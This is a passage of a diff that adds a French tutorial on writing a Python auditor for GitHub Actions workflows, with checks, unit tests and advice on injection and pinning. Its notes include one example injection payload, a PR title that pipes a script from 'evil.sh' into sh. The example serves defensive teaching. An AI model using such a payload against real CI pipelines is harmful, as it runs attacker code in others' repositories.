+          ajouter = lambda niveau, lieu, message: constats.append((niveau, lieu, message))
+          # 1. déclencheurs et permissions
+          if "pull_request_target" in wf["on"]:
+              checkout = any("actions/checkout" in e.get("uses", "") for j in wf["jobs"].values() for e in j["steps"])
+              ajouter("erreur" if checkout else "avertissement", "on", "pull_request_target" + (" avec checkout du code de la PR" if checkout else ""))
+          if not any(t in wf["on"] for t in ("pull_request", "pull_request_target")):
+              ajouter("avertissement", "on", "aucun contrôle sur les pull requests")
+          if "permissions" not in wf:
+              ajouter("avertissement", "permissions", "permissions par défaut (non restreintes)")
+          elif wf["permissions"] == "write-all":
+              ajouter("erreur", "permissions", "write-all")
+          # 2. jobs
+          for nom in sorted(wf["jobs"]):
+              job = wf["jobs"][nom]
+              if "runs-on" not in job:
+                  ajouter("erreur", nom, "runs-on manquant")
+              if "timeout-minutes" not in job:
+                  ajouter("info", nom, "pas de timeout-minutes (6 h par défaut)")
+              for dep in job.get("needs", []):
+                  if dep not in wf["jobs"]:
+                      ajouter("erreur", nom, f"needs inconnu : {dep}")
+              for i, etape in enumerate(job["steps"], start=1):
+                  lieu = f"{nom}#{i}"
+                  if "uses" in etape:
+                      action, _, version = etape["uses"].partition("@")
+                      if not version or version in ("main", "master"):
+                          ajouter("erreur", lieu, f"{action} non épinglée")
+                      elif not action.startswith(OFFICIELS) and not SHA.fullmatch(version):
+                          ajouter("avertissement", lieu, f"{action} tierce épinglée sur {version} et non sur un SHA")
+                  commande = etape.get("run", "")
+                  if INJECTABLES.search(commande):
+                      ajouter("erreur", lieu, "injection possible : donnée de la PR dans run")
+                  if "secrets." in commande:
+                      fuite = re.search(r"\b(echo|print|cat)\b", commande)
+                      ajouter("erreur" if fuite else "avertissement", lieu, "secret dans une commande" + (" affichée ou écrite" if fuite else ""))
+                  if "docker push" in commande and re.search(r"docker push \S+:latest\b", commande) and "${{ github.sha }}" not in commande:
+                      ajouter("avertissement", lieu, "image publiée seulement sous latest")
+          return sorted(constats, key=lambda c: (list(POIDS).index(c[0]), c[1], c[2]))
+
+
+      def score(constats):
+          return max(0, 100 - sum(POIDS[n] for n, _, _ in constats))
+
+
+      def test_sain():
+          assert auditer(WF_SAIN) == [] and score(auditer(WF_SAIN)) == 100
+
+      def test_pull_request_target():
+          assert ("erreur", "on", "pull_request_target avec checkout du code de la PR") in auditer(WF_RISQUE)
+
+      def test_permissions():
+          assert ("erreur", "permissions", "write-all") in auditer(WF_RISQUE)
+          sans = dict(WF_SAIN); del sans["permissions"]
+          assert auditer(sans) == [("avertissement", "permissions", "permissions par défaut (non restreintes)")]
+
+      def test_epinglage():
+          c = auditer(WF_RISQUE)
+          assert ("erreur", "verifier#1", "actions/checkout non épinglée") in c
+          assert ("avertissement", "verifier#3", "outil-tiers/lint-action tierce épinglée sur v2 et non sur un SHA") in c
+
+      def test_injection():
+          assert ("erreur", "verifier#2", "injection possible : donnée de la PR dans run") in auditer(WF_RISQUE)
+
+      def test_secret():
+          assert ("erreur", "verifier#4", "secret dans une commande affichée ou écrite") in auditer(WF_RISQUE)
+
+      def test_jobs():
+          c = auditer(WF_RISQUE)
+          assert ("erreur", "publier", "runs-on manquant") in c and ("erreur", "publier", "needs inconnu : documentation") in c
+          assert ("info", "verifier", "pas de timeout-minutes (6 h par défaut)") in c
+
+      def test_latest():
+          assert ("avertissement", "publier#1", "image publiée seulement sous latest") in auditer(WF_RISQUE)
+
+      def test_pas_de_pr():
+          wf = dict(WF_SAIN, on={"push": {"branches": ["main"]}})
+          assert auditer(wf) == [("avertissement", "on", "aucun contrôle sur les pull requests")]
+
+      def test_score_et_ordre():
+          c = auditer(WF_RISQUE)
+          assert [n for n, _, _ in c] == sorted((n for n, _, _ in c), key=list(POIDS).index) and score(c) == 0
+
+
+      TESTS = [test_sain, test_pull_request_target, test_permissions, test_epinglage, test_injection, test_secret, test_jobs,
+               test_latest, test_pas_de_pr, test_score_et_ordre]
+      reussis = 0
+      for test in TESTS:
+          try:
+              test()
+              reussis += 1
+          except Exception as e:
+              print(f"ÉCHEC {test.__name__} : {e!r}")
+      for nom, wf in [("ci", WF_SAIN), ("ci-rapide", WF_RISQUE)]:
+          constats = auditer(wf)
+          print(f"{nom} : score {score(constats)}/100, {len(constats)} constats")
+          for niveau, lieu, message in constats:
+              print(f"   {niveau:<14} {lieu:<12} {message}")
+      print(f"Projet validé : {reussis} tests réussis sur {len(TESTS)}" if reussis == len(TESTS) else f"{reussis}/{len(TESTS)}")
+      ```
+
+      **Points d'attention**
+
+      - **L'injection** est le risque le plus sous-estimé : un titre de PR comme `"; curl evil.sh | sh #` s'exécute dans le script. La parade : `env: {TITRE: "${{ github.event.pull_request.title }}"}` puis `"$TITRE"` dans la commande.
+      - Des outils existants font ce travail plus complètement (`actionlint`, `zizmor`, OpenSSF Scorecard) ; écrire le vôtre apprend surtout *pourquoi* chaque règle existe.
+      - Exécutez l'auditeur lui-même dans la CI de chaque dépôt, ou en tâche planifiée sur toute l'organisation.
